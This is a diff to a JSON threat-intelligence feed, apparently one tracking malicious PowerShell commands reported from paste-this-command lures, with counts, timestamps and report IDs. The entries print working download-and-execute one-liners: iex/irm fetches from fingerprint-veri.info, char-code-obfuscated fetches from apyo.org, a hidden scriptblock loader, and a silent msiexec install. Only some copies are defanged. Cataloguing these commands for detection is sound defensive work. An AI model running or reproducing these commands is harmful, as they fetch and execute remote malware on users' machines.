@@ -442,20 +442,6 @@
     ]
   },
   {
-    "Pattern": "powershell -w h \"iex(irm \\'fingerprint-veri.info/d8fc26fb3c8ae49a\\'); Start-Sleep -Seconds 30\"; exit",
-    "DistinctPayloadCount": 1,
-    "ReportCount": 2,
-    "FirstSeen": "2026-11-30T21:24:02.295000+00:00",
-    "LastSeen": "2026-12-01T07:01:55.040000+00:00",
-    "ReportIds": [
-      "cmx3rzqcx07ye0omlhr73l324",
-      "cmx4cmw0z0g5h0oml1lsv1muw"
-    ],
-    "PayloadExamples": [
-      "powershell -w h \"iex(irm \\'fingerprint-veri[.]info/d8fc26fb3c8ae49a\\'); Start-Sleep -Seconds 30\"; exit"
-    ]
-  },
-  {
     "Pattern": "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"<URL>\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
     "DistinctPayloadCount": 1,
     "ReportCount": 1,
@@ -664,19 +650,6 @@
     ]
   },
   {
-    "Pattern": "powershell \"for(){$kbkb={&($($bahz='';(0x69, 0x65, 0x78)|%{$bahz=$bahz+[char]$_};$bahz)) $($u='https://' + 'apyo.org/lT29'; & {&($($etzn='';(0x69, 0x72, 0x6d)|%{$etzn=$etzn+[char]$_};$etzn)) $u})}; $x={& $kbkb}; & $x;break}\"",
-    "DistinctPayloadCount": 1,
-    "ReportCount": 1,
-    "FirstSeen": "2026-11-30T21:26:28.256000+00:00",
-    "LastSeen": "2026-11-30T21:26:28.256000+00:00",
-    "ReportIds": [
-      "cmx3s2uyv08550oml9gayu5t4"
-    ],
-    "PayloadExamples": [
-      "powershell \"for(){$kbkb={&($($bahz='';(0x69, 0x65, 0x78)|%{$bahz=$bahz+[char]$_};$bahz)) $($u='https://' + 'apyo[.]org/lT29'; & {&($($etzn='';(0x69, 0x72, 0x6d)|%{$etzn=$etzn+[char]$_};$etzn)) $u})}; $x={& $kbkb}; & $x;break}\""
-    ]
-  },
-  {
     "Pattern": "powershell \"for(){$tkud={&($($xlql='';(0x69, 0x65, 0x78)|%{$xlql=$xlql+[char]$_};$xlql)) $($u='https://' + 'apyo.org/Lhe0'; & {&($($ypxt='';(0x69, 0x72, 0x6d)|%{$ypxt=$ypxt+[char]$_};$ypxt)) $u})}; $x={& $tkud}; & $x;break}\"",
     "DistinctPayloadCount": 1,
     "ReportCount": 1,
@@ -739,6 +712,19 @@
     ],
     "PayloadExamples": [
       "powershell -nop -noni -windowstyle hidden \"&([scriptblock]::Create((iwr https://workbrfr[.]com/d8709d495fb1719a -useb).Content))\"; exit"
+    ]
+  },
+  {
+    "Pattern": "powershell -w h \"iex(irm \\'fingerprint-veri.info/d8fc26fb3c8ae49a\\'); Start-Sleep -Seconds 30\"; exit",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 1,
+    "FirstSeen": "2026-12-01T07:01:55.040000+00:00",
+    "LastSeen": "2026-12-01T07:01:55.040000+00:00",
+    "ReportIds": [
+      "cmx4cmw0z0g5h0oml1lsv1muw"
+    ],
+    "PayloadExamples": [
+      "powershell -w h \"iex(irm \\'fingerprint-veri[.]info/d8fc26fb3c8ae49a\\'); Start-Sleep -Seconds 30\"; exit"
     ]
   }
 ]
